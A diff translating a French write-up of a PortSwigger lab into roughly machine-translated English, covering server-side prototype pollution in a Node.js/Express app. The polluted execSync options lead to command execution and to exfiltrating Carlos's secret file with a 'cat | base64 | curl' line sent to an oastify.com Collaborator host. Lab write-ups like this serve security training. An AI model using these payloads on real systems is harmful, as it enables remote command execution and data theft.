@@ -1,37 +1,56 @@
 ---
+description: >-
+  Exfiltration of Sensitive Data via Server-side Prototype Pollution notes for PortSwigger Web Security Academy labs, including exploitation workflow, payload testing, Burp Suite validation, and remediation context.
 icon: code-branch
+layout:
+  width: default
+  title:
+    visible: true
+  description:
+    visible: false
+  tableOfContents:
+    visible: true
+  outline:
+    visible: true
+  pagination:
+    visible: false
+  metadata:
+    visible: true
+  tags:
+    visible: true
+  actions:
+    visible: true
 ---
+# Exfiltration of Sensitive Data via Server-side Prototype Pollution
 
-# Exfiltration de données sensibles via la pollution de prototype côté serveur
-
-### Exfiltrating sensitive data via server-side prototype pollution
+### Exfiltrating Sensitive Data via Server-side Prototype Pollution
 
 {% embed url="https://portswigger.net/web-security/prototype-pollution/server-side/lab-exfiltrating-sensitive-data-via-server-side-prototype-pollution" %}
 
-**Description du laboratoire**
+**Description of lab**
 
-Ce laboratoire repose sur **Node.js** et le framework **Express**. L’application est vulnérable à une **pollution de prototype côté serveur** car elle fusionne de manière non sécurisée des données contrôlées par l’utilisateur dans des objets JavaScript côté serveur.
+This lab is based on **Node.js** and the framework **Express**. The application is vulnerable to a **server-side prototype pollution** because it unsecuredly merges user-controlled data into server-side JavaScript objects.
 
-À cause de cette configuration, il est possible de polluer `Object.prototype` afin d’injecter et d’exécuter des **commandes système arbitraires**.
+Because of this configuration it is possible to pollute `Object.prototype` in order to inject and execute **arbitrary system controls**.
 
-Objectifs du laboratoire :
+Lab objectives:
 
-* Identifier un point de pollution de prototype permettant d’ajouter des propriétés arbitraires à `Object.prototype`.
-* Trouver un _gadget_ exploitable pour injecter et exécuter des commandes système.
-* Déclencher l’exécution d’une commande qui divulgue le contenu du répertoire personnel de Carlos (`/home/carlos`) vers un serveur **Burp Collaborator** public.
-* Exfiltrer le contenu d’un fichier secret présent dans ce répertoire et soumettre la valeur obtenue.
+* Identify a prototype pollution point to add arbitrary properties to `Object.prototype`.
+* Find a usable  gadget  to inject and execute system commands.
+* Start executing a command that discloses the contents of Carlos' personal directory (`/home/carlos`) to a public **Burp Collaborator** server.
+* Exfil the contents of a secret file in this directory and submit the value obtained.
 
-Un accès administrateur est déjà disponible. Connexion possible avec :
+Administrator access is already available. Connection possible with:
 
-* **Identifiants** : `wiener:peter`
+* **Identifiers**: `wiener:peter`
 
 <figure><img src="../../.gitbook/assets/{7DC6F887-C737-46B2-8CED-20BF49B4C475}.png" alt=""><figcaption></figcaption></figure>
 
-**Point d’entrée vulnérable**
+**Vulnerable entry point**
 
-La fonctionnalité de **modification de l’adresse** est vulnérable à la pollution de prototype.
+The functionality of **address modification** is vulnerable to prototype pollution.
 
-Requête envoyée :
+Request sent:
 
 ```json
 {
@@ -52,9 +71,9 @@ Requête envoyée :
 
 <figure><img src="../../.gitbook/assets/{AD2A366F-A138-419B-8F9E-9015333AAFE8}.png" alt=""><figcaption></figcaption></figure>
 
-**Confirmation de la pollution**
+**Confirmation of pollution**
 
-La réponse du serveur confirme la pollution de `Object.prototype` et l’élévation de privilèges :
+The server response confirms `Object.prototype` pollution and elevation of privileges:
 
 ```json
 {
@@ -72,11 +91,11 @@ La réponse du serveur confirme la pollution de `Object.prototype` et l’élév
 }
 ```
 
-**Fonctionnalité exploitable côté admin**
+**Administrative operationality**
 
 <figure><img src="../../.gitbook/assets/{ACFA5730-5607-416D-AA79-747733268EC5}.png" alt=""><figcaption></figcaption></figure>
 
-Dans le panneau d’administration, une option **Run maintenance** est disponible. Elle envoie la requête suivante :
+In the administration panel, a **Run maintenance** option is available. She sends the following request:
 
 {% code overflow="wrap" %}
 ```json
@@ -84,7 +103,7 @@ Dans le panneau d’administration, une option **Run maintenance** est disponibl
 ```
 {% endcode %}
 
-Cette fonctionnalité utilise `child_process.execSync()` côté serveur. Cette fonction accepte notamment les paramètres `shell` et `input`, ce qui constitue un gadget exploitable via la pollution de prototype.
+This feature uses `child_process.execSync()` server side. This function includes `shell` and `input` parameters, which is a gadget that can be exploited via prototype pollution.
 
 {% embed url="https://nodejs.org/api/child_process.html#child_processexecsynccommand-options" %}
 
@@ -92,7 +111,7 @@ Cette fonctionnalité utilise `child_process.execSync()` côté serveur. Cette f
 
 **Injection de commandes via `execSync`**
 
-En polluant `__proto__`, il est possible de contrôler les options passées à `execSync` :
+In `__proto__` pollutant, it is possible to control the options passed to `execSync`:
 
 ```bash
 __proto__": {
@@ -103,13 +122,13 @@ __proto__": {
 
 <figure><img src="../../.gitbook/assets/{5ADC9FB2-0B2F-44C2-A792-34E8433FB3BD}.png" alt=""><figcaption></figcaption></figure>
 
-Lors de l’exécution du job de maintenance, celui-ci échoue côté application, mais une requête est bien envoyée au **Burp Collaborator**, confirmant l’exécution de commande.
+When performing the maintenance job, it fails on the application side, but a query is sent to **Burp Collaborator**, confirming command execution.
 
 <figure><img src="../../.gitbook/assets/{F16C0832-DEDA-4D4E-9F65-AF7973CA4016}.png" alt=""><figcaption></figcaption></figure>
 
-**Exfiltration du fichier secret**
+**Exfiltration of secret file**
 
-Pour exfiltrer le contenu du fichier secret de Carlos, la charge utile suivante est utilisée :
+To exfil the contents of Carlos' secret file, the following payload is used:
 
 ```json
 "__proto__": {OU
@@ -124,7 +143,7 @@ OU:
 cat /home/carlos/ | base64 | curl -d @- xij5wpecnt9c8cso5mvxsgk4avgo4hs6.oastify.com
 ```
 
-Requête complète :
+Full request:
 
 ```json
 {
@@ -141,9 +160,9 @@ Requête complète :
 }
 ```
 
-**Résultat**
+**Result**
 
-Le serveur Burp Collaborator reçoit une requête contenant la valeur du fichier secret :
+The Burp Collaborator server receives a request containing the value of the secret file:
 
 ```bash
 I8jYiV1Nkj3IiWR0sbp5fpgVd5NXbAfR
